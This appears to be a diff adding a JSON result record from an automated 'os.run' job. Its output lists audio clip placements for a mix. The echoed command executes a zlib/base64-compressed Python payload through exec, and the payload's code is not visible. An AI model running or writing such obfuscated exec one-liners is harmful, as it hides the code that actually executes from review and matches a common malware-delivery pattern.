@@ -1,0 +1,17 @@
+{
+  "v": 1,
+  "id": "task-20261202-mix-v6-001",
+  "replyTo": "task-20261202-mix-v6-001",
+  "cmd": "os.run",
+  "ok": true,
+  "at": "2026-12-02T14:20:47.266120+00:00",
+  "result": {
+    "ok": true,
+    "exit_code": 0,
+    "stdout": "$ python -c exec(__import__('zlib').decompress(__import__('base64').b64decode('eNqlllmr4zYUgN/zK8SUwVYiK16z+OKBoZQyZeYytLdQCKEotpK4iRdk2Un+fY+k+Ma5kyktzYOj5TtHZ/OR86KuhERNu6lFlfKmIUwIdiEn1nHyV1OVI8EkT8LQc90n9JyIqi0zO4rowluO1RYeVa1MtBDVT9vaWmTlUneNx8+jr58/PidKDz1WLGtsa7V6l++cbHd2snbjeLSog3cEAU5Q2R6PBAV0RpAH4gSt3jWXMnUat8dmNIoIWtIg6mmP+osh6V9Jw3gBDXrSpctgSAZXUjEKjeh8oNW9Y8OeBb/huaTeEF1qdJufgYxYjy7pDFjfo+GA9RZDdnNlAVJ++f7N2jcBmPUkIEprSP0BORui8x6dUx+UBi5dRG+1mvMXva2Bb9CALh+jXp+AIKIenBwsvrXUgG6vMwypC8rCiC6/Q/beh5BVeM5VaF+TOgTTHgQkJChyByGFrA7R7IoCoyIaeXceedGQ5T3rKxOhpO9cWlt49PLx159/ekmgOOfRaFsJVLKCE0kkLzOStmoArw/KS6TKPB4h+GV8iwTsc2HLGps19WPJytpui5rvLGI5HTy4EJVQkxweP8bTX/KybZzfWJltqvPUmqjD1q/y+RbBiTFiE1DkSIs0Utiwgu8QtmngWHitXPwBzPZ6fpsfJRcxg5OYNjp5T4Ot9V7WN/ErCcg28I9cWcZSeHp6JMyJ+pUnVp3XPPasm7Bgp+TWRKhoS5uRlNWyFfxP6BA1NIkX0XKS7nl60ENMG5nB1k0HB7pEb3sJqMaauSR9YJUHZg18Vtm4xfkHVHDWwKmoqTlP9wh2XzdPeZnkpbQhNL7pXk9oX9X9mnftaD1eH5KCnW1bRbXDSFVAp7J9WcVxtMZEJZu1R6kqBDTJfVIfxi713FcNR9bI5MhL+3LTqtTkSo1g5Y7bZtcB04hLHLBmUDTq1/BdclnlcT4BZH23Bc7bTVvY3bi7GQc8ngKKx2BK9EHuY2OFln9CG8HZ4ZbzjuXHxFYhdCQeVpKSmapwfNDMBFyM7g3TWfCTIi9tT/VsPR/br4J4amtRjO/E7rPoq7jpgjTT0X9M0/9LEUtTtfGUlgCMHiTHJUq7S25JwuQ+Rd9Jz79MzV1kwJpJ8lDoCYGFkwREtYAomsQGegqrRpduD6VE/NhwdZlGmtvp5JguNlWOgCDxuDPDJFTx0FBxTmy1900E8XiHdSVo36+q+5euOEN/WSxjtBsnajAtziYfVXP9RpB95kpthdFCnh0g8KNQlzhG0A1WsD/J1xMV1PV4Z5QKlXnrx8+fvlpE92ALGqCEp6oZ6BDmQDUhPnSnrBX9ojlW16Pe2rG87Pd2sIJHNbwPj2tIWRPH87dVNAL3lRAEYBmaDB4SNZ7W/av1xrXnq2vgUHIYevT505dPL705BxKAOadc7pH6+qJVDbZ/ezFcv570bd/NKKDQn08bCyPWoJOx50QbLst0z8oS0mZ7kAW91LCiPuWZ3Nt+v7QVEE8VHvv2Up3oSeSS663GvuvHe/i2U8FyAn8O3zcqs2o0J8qfbqzHGN8HcY2prDYXCbrAwS65+fSFZzmbMmgIzLn6JXjNcsEzJz1yVjqd+qALrSdU/bPYNRxGSouMxNsLaXgBXx7dwt33LuOHMXcKVsOfGw8mnr5inVSvpVV9MTN97+rL1Nnoibf0D2oGZWyZj2mto+q2R7ZrYDzZQhttJBNAVOuHN6nkZzOCGjbl9OX3P6CYqLlH0yqDnb8Bw4dhtg==')).decode())\nCLIP ig-dgx-dub-1.mp3 t 0.0 tempo 1.0 dur 3.6 gain 0.51\nCLIP sync-s01.mp3 t 6.55 tempo 1.37 dur 3.06 gain 0.49\nCLIP sync-s02.mp3 t 9.35 tempo 0.93 dur 2.99 gain 0.49\nCLIP sync-s03.mp3 t 13.35 tempo 1.03 dur 2.71 gain 2.72\nCLIP sync-s04.mp3 t 15.8 tempo 1.09 dur 3.46 gain 0.51\nCLIP fix-s05a.mp3 t 19.68 tempo 1.18 dur 1.86 gain 0.43\nCLIP fix-s05b.mp3 t 21.55 tempo 1.0 dur 1.02 gain 0.48\nCLIP sync-s06.mp3 t 22.38 tempo 1.06 dur 1.89 gain 0.44\nCLIP sync-s07.mp3 t 27.25 tempo 1.0 dur 3.45 gain 0.49\nCLIP fix-s08a.mp3 t 32.25 tempo 1.0 dur 1.36 gain 2.78\nCLIP fix-s11.mp3 t 35.12 tempo 1.0 dur 3.02 gain 0.5\nCLIP fix-s10a.mp3 t 44.05 tempo 1.0 dur 0.98 gain 2.74\nCLIP fix-s10b.mp3 t 46.5 tempo 1.2 dur 1.34 gain 2.92\nCLIP fix-s10c.mp3 t 47.84 tempo 0.9 dur 2.43 gain 0.54\nCLIP fix-s10d.mp3 t 50.55 tempo 1.15 dur 0.98 gain 0.52\nCLIP fix-s10e.mp3 t 52.9 tempo 1.0 dur 2.51 gain 3.19\nMUX 0\n",
+    "stderr": "",
+    "log": "C:\\projects\\jinus-v1.1.0\\mailbox110\\outbox\\osrun-20261202-175047.log",
+    "duration_ms": 8046,
+    "success": true
+  }
+}
